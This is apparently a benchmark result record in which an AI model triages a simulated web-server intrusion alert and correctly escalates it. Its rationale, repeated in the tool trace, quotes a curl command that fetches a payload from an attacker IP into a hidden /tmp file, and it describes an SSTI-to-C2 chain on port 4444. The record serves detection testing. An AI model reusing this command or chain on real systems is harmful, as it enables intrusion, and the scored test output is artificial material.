@@ -1,0 +1,102 @@
+{
+  "suite_version": "2026.12.v1",
+  "cache_key": "36a29bed35296528",
+  "timestamp_utc": "2026-12-28T11:36:16.804874+00:00",
+  "model_id": "workers-ai/@cf/deepseek-ai/deepseek-v4.1-flash-1017",
+  "model_slug": "cf-deepseek-v4.1-flash",
+  "model_display_name": "DeepSeek V4.1 Flash",
+  "provider": "workers-ai",
+  "track": "baseline_triage",
+  "scenario_id": "ta0002_tp_webserver_lotl_script_exec",
+  "tactic_id": "TA0002",
+  "tactic_name": "Execution",
+  "ground_truth_label": "true_positive",
+  "status": "ok",
+  "error": null,
+  "raw_decision": {
+    "decision": "escalate",
+    "confidence": 0.97,
+    "tactic_id": "TA0002",
+    "technique_ids": [
+      "T1190",
+      "T1059.004",
+      "T1105",
+      "T1036.005",
+      "T1571",
+      "T1071.001"
+    ],
+    "cited_evidence_ids": [
+      "ev_ta0002_tp_001",
+      "ev_ta0002_tp_002",
+      "ev_ta0002_tp_003",
+      "ev_ta0002_tp_004",
+      "ev_ta0002_tp_005"
+    ],
+    "benign_analysis": "Tested the hypothesis that the java report-render worker legitimately shells out to fetch templates/assets. Rejected: peer prevalence is 0.0% (no other prod-web-tier host has ever produced java->sh->curl), there are no matching suppressions or maintenance windows, and the host's genuine automation (nginx reload ev_ta0002_tp_006, log append ev_ta0002_tp_008, node_exporter ev_ta0002_tp_009, falcon-sensor ev_ta0002_tp_011) is clearly separate from this chain. The chain's content is not rendering work: a template-expression payload hits /api/v1/report/render (ev_ta0002_tp_001), then a hidden dot-file binary is downloaded to /tmp (ev_ta0002_tp_002, ev_ta0002_tp_003), executed unsigned as a daemon (ev_ta0002_tp_004), and beacons to the same external IP on port 4444 (ev_ta0002_tp_005). No benign workflow stages hidden /tmp binaries or opens 4444/tcp egress.",
+    "rationale": "Mature 60-day baseline (mean 0.05/h, stddev 0.68) with a 7.28σ, 5-event burst on app-web-07, 0.0% peer prevalence, and no suppressions. Telemetry shows a complete intrusion chain: WAF logs a suspicious POST with a template-expression payload to /api/v1/report/render from 198.51.100.120 (ev_ta0002_tp_001); the java worker spawns /bin/sh running `curl -sS http://198.51.100.120/stage.bin -o /tmp/.cache_upd` as www-data (ev_ta0002_tp_002); auditd records the hidden executable created in /tmp (ev_ta0002_tp_003); the unsigned binary is launched with `--daemon` (ev_ta0002_tp_004); and the host opens outbound TCP to 198.51.100.120:4444 (ev_ta0002_tp_005). This is SSTI-to-RCE with ingress tool transfer, masquerading, and C2 — immediate analyst triage and host isolation required."
+  },
+  "scores": {
+    "overall": 0.9999,
+    "decision_correct": true,
+    "decision_score": 1.0,
+    "false_positive": false,
+    "false_negative": false,
+    "evidence_grounding": 1.0,
+    "hallucinated_citations": 0,
+    "cited_valid_ids": [
+      "ev_ta0002_tp_001",
+      "ev_ta0002_tp_002",
+      "ev_ta0002_tp_003",
+      "ev_ta0002_tp_004",
+      "ev_ta0002_tp_005"
+    ],
+    "cited_invalid_ids": [],
+    "mitre_accuracy": 1.0,
+    "query_validity": null,
+    "brier_score": 0.0009,
+    "soar_safety": null,
+    "soar_violation": false,
+    "tool_calls_total": 1,
+    "notes": []
+  },
+  "usage": {
+    "prompt_tokens": 3999,
+    "completion_tokens": 1501,
+    "cached_tokens": 1536,
+    "neurons": 231.75599670410156,
+    "cost_usd": 0.00254932,
+    "api_calls": 1,
+    "latency_ms": 10280.77
+  },
+  "trace": [
+    {
+      "turn": 1,
+      "tool_name": "submit_baseline_decision",
+      "arguments": {
+        "decision": "escalate",
+        "confidence": 0.97,
+        "tactic_id": "TA0002",
+        "technique_ids": [
+          "T1190",
+          "T1059.004",
+          "T1105",
+          "T1036.005",
+          "T1571",
+          "T1071.001"
+        ],
+        "cited_evidence_ids": [
+          "ev_ta0002_tp_001",
+          "ev_ta0002_tp_002",
+          "ev_ta0002_tp_003",
+          "ev_ta0002_tp_004",
+          "ev_ta0002_tp_005"
+        ],
+        "benign_analysis": "Tested the hypothesis that the java report-render worker legitimately shells out to fetch templates/assets. Rejected: peer prevalence is 0.0% (no other prod-web-tier host has ever produced java->sh->curl), there are no matching suppressions or maintenance windows, and the host's genuine automation (nginx reload ev_ta0002_tp_006, log append ev_ta0002_tp_008, node_exporter ev_ta0002_tp_009, falcon-sensor ev_ta0002_tp_011) is clearly separate from this chain. The chain's content is not rendering work: a template-expression payload hits /api/v1/report/render (ev_ta0002_tp_001), then a hidden dot-file binary is downloaded to /tmp (ev_ta0002_tp_002, ev_ta0002_tp_003), executed unsigned as a daemon (ev_ta0002_tp_004), and beacons to the same external IP on port 4444 (ev_ta0002_tp_005). No benign workflow stages hidden /tmp binaries or opens 4444/tcp egress.",
+        "rationale": "Mature 60-day baseline (mean 0.05/h, stddev 0.68) with a 7.28σ, 5-event burst on app-web-07, 0.0% peer prevalence, and no suppressions. Telemetry shows a complete intrusion chain: WAF logs a suspicious POST with a template-expression payload to /api/v1/report/render from 198.51.100.120 (ev_ta0002_tp_001); the java worker spawns /bin/sh running `curl -sS http://198.51.100.120/stage.bin -o /tmp/.cache_upd` as www-data (ev_ta0002_tp_002); auditd records the hidden executable created in /tmp (ev_ta0002_tp_003); the unsigned binary is launched with `--daemon` (ev_ta0002_tp_004); and the host opens outbound TCP to 198.51.100.120:4444 (ev_ta0002_tp_005). This is SSTI-to-RCE with ingress tool transfer, masquerading, and C2 — immediate analyst triage and host isolation required."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Terminal verdict submitted."
+    }
+  ]
+}
